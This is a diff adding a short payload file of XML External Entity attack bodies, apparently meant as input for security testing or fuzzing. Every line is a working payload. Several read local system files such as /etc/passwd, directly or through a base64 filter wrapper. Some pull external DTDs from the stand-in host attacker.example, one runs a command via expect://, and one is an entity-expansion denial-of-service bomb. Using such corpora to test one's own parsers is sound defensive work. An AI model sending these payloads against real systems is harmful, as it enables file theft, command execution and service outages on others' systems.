@@ -1,0 +1,12 @@
+# XML external entities. Each line is a whole XML body; lines starting with
+# "# " are comments.
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://attacker.example/x">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.example/evil.dtd"> %xxe;]><foo>x</foo>
+<?xml version="1.0"?><!DOCTYPE foo SYSTEM "http://attacker.example/evil.dtd"><foo>x</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">]><lolz>&lol3;</lolz>
+<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
+<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe PUBLIC "-//x//y" "file:///c:/windows/win.ini">]><foo>&xxe;</foo>
